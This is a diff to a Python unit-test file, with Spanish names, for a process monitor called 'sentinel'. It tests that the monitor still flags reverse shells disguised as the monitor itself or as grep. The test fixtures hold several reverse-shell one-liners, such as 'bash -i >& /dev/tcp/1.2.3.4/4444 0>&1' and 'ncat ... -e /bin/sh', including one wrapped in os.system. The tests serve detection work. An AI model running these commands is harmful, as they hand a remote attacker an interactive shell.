@@ -86,9 +86,37 @@ class PorLineasTests(unittest.TestCase):
         self.assertEqual([(p, c) for p, c, _ in r], [("10", "bash")])
 
     def test_herramientas_programas_omitidos_y_destinos_locales(self):
-        procs = [("11", "ncat", "ncat 203.0.113.9 443 -e /bin/sh"), ("12", "bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/80"), ("13", "python3", "python3 -m sentinel monitor /dev/tcp/x/1")]
+        procs = [("11", "ncat", "ncat 203.0.113.9 443 -e /bin/sh"), ("12", "bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/80")]
         self.assertEqual([p for p, _, _ in equipo.indicios_en_lineas(procs)], ["11"])
         self.assertEqual(list(equipo.indicios_en_lineas(procs, {"ncat"})), [])
+
+    REVERSA = "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1"
+    LANZADOR = "/usr/bin/python3 -I -u -c import sys; sys.path.insert(0, sys.argv[1]); sys.argv[0] = 'sentinel'; from sentinel.cli import main; sys.exit(main(sys.argv[2:])) /opt/sentinel monitor"
+
+    def avisos(self, procs, rutas, uid="0"):
+        """Pasa la lista por indicios_en_lineas con rutas reales simuladas (pid -> ruta) y el uid que diría `ps`."""
+        with mock.patch.object(equipo.procmac, "ruta_real", side_effect=lambda pid: rutas.get(str(pid))), mock.patch.object(equipo.core, "run", return_value=(0, uid + "\n")):
+            return [p for p, _, _ in equipo.indicios_en_lineas(procs)]
+
+    def test_nombrar_sentinel_o_grep_no_esconde_una_shell_reversa(self):
+        procs = [("20", "bash", f"bash -c '{self.REVERSA}' sentinel"), ("21", "bash", f"bash -c '{self.REVERSA}' x grep y"), ("22", "bash", f"bash -c '{self.REVERSA}' sentinel monitor -m sentinel")]
+        rutas = {"20": "/bin/bash", "21": "/bin/bash", "22": "/bin/bash"}
+        self.assertEqual(self.avisos(procs, rutas), ["20", "21", "22"])
+        self.assertEqual(self.avisos(procs, {}), ["20", "21", "22"])         # sin ruta real no se salta nada
+
+    def test_el_sentinel_real_y_un_grep_real_no_avisan(self):
+        procs = [("30", "python3", self.LANZADOR + " /dev/tcp/1.2.3.4/4444"), ("31", "grep", "grep -r /dev/tcp/1.2.3.4/4444 /var/log")]
+        rutas = {"30": "/usr/bin/python3", "31": "/usr/bin/grep"}
+        self.assertEqual(self.avisos(procs, rutas), [])
+
+    def test_sentinel_falso_avisa(self):
+        procs = [("40", "python3", self.LANZADOR + " /dev/tcp/1.2.3.4/4444")]
+        self.assertEqual(self.avisos(procs, {"40": "/usr/bin/python3"}, uid="501"), ["40"])                       # no corre como root
+        self.assertEqual(self.avisos(procs, {"40": "/tmp/bash"}), ["40"])                                           # el programa real no es Python
+        falso = [("41", "python3", "python3 -c import os; from sentinel.cli import main; os.system('bash -i >& /dev/tcp/1.2.3.4/4444 0>&1')")]
+        self.assertEqual(self.avisos(falso, {"41": "/usr/bin/python3"}), ["41"])
+        disfrazado = [("42", "grep", f"grep -q x; {self.REVERSA}")]
+        self.assertEqual(self.avisos(disfrazado, {"42": "/tmp/malo"}), ["42"])                                      # se llama grep pero no lo es
 
     def test_sin_proc_se_usa_ps(self):
         with mock.patch.object(plataforma, "tiene_proc", return_value=False), mock.patch.object(equipo, "lineas_ps", return_value=iter([("10", "bash", PUERTO_443)])):
